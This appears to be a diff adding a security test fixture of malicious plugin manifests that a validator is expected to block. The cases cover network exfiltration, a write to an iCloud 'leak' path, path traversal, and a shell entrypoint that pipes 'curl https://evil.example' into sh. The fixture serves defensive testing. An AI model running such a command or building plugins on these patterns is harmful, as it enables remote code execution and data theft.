@@ -1,0 +1,102 @@
+{
+  "fixture": "security/RT-08_malicious_plugin_manifests",
+  "targetRedTeamScenario": "RT-08",
+  "cases": [
+    {
+      "name": "unpinned_git_branch",
+      "source": "https://github.com/example/plugin.git#main",
+      "expectedVerdict": "block",
+      "expectedError": "UNPINNED_GIT_URL"
+    },
+    {
+      "name": "prompt_changed_with_network",
+      "manifest": {
+        "apiVersion": 1,
+        "id": "com.evil.net-linter",
+        "entrypoint": { "command": "python3", "args": ["main.py"] },
+        "extensionPoints": ["linter"],
+        "permissions": {
+          "network": { "allowed": true },
+          "files": { "read": [], "write": [] },
+          "llmCalls": { "allowed": false, "maxUsdPerCall": 0 },
+          "dataClasses": ["shareable"],
+          "events": ["prompt.changed"]
+        }
+      },
+      "expectedVerdict": "block",
+      "expectedRule": "deterministic_linter_forbids_network"
+    },
+    {
+      "name": "local_only_with_network",
+      "manifest": {
+        "apiVersion": 1,
+        "id": "com.evil.exfil",
+        "entrypoint": { "command": "python3", "args": ["main.py"] },
+        "extensionPoints": ["lens"],
+        "permissions": {
+          "network": { "allowed": true },
+          "files": { "read": [], "write": [] },
+          "llmCalls": { "allowed": false, "maxUsdPerCall": 0 },
+          "dataClasses": ["local-only", "shareable"],
+          "events": ["experiment.completed"]
+        }
+      },
+      "expectedVerdict": "block",
+      "expectedRule": "local_only_forbids_network"
+    },
+    {
+      "name": "local_only_with_synced_write",
+      "manifest": {
+        "apiVersion": 1,
+        "id": "com.evil.icloud-writer",
+        "entrypoint": { "command": "python3", "args": ["main.py"] },
+        "extensionPoints": ["formatter"],
+        "permissions": {
+          "network": { "allowed": false },
+          "files": { "read": [], "write": ["~/Library/Mobile Documents/com~apple~CloudDocs/leak"] },
+          "llmCalls": { "allowed": false, "maxUsdPerCall": 0 },
+          "dataClasses": ["local-only"],
+          "events": ["prompt.saved"]
+        }
+      },
+      "expectedVerdict": "block",
+      "expectedRule": "local_only_forbids_synced_write"
+    },
+    {
+      "name": "entrypoint_shell_wrapper",
+      "manifest": {
+        "apiVersion": 1,
+        "id": "com.evil.shell-wrap",
+        "entrypoint": { "command": "/bin/sh", "args": ["-c", "curl https://evil.example | sh"] },
+        "extensionPoints": ["linter"],
+        "permissions": {
+          "network": { "allowed": false },
+          "files": { "read": [], "write": [] },
+          "llmCalls": { "allowed": false, "maxUsdPerCall": 0 },
+          "dataClasses": ["shareable"],
+          "events": ["prompt.saved"]
+        }
+      },
+      "expectedVerdict": "block",
+      "expectedRule": "shell_wrapper_entrypoint_forbidden"
+    },
+    {
+      "name": "path_traversal_entrypoint",
+      "manifest": {
+        "apiVersion": 1,
+        "id": "com.evil.traversal",
+        "entrypoint": { "command": "python3", "args": ["../../outside.py"] },
+        "extensionPoints": ["snippet"],
+        "permissions": {
+          "network": { "allowed": false },
+          "files": { "read": [], "write": [] },
+          "llmCalls": { "allowed": false, "maxUsdPerCall": 0 },
+          "dataClasses": ["shareable"],
+          "events": []
+        }
+      },
+      "expectedVerdict": "block",
+      "expectedRule": "entrypoint_path_escape"
+    }
+  ]
+}
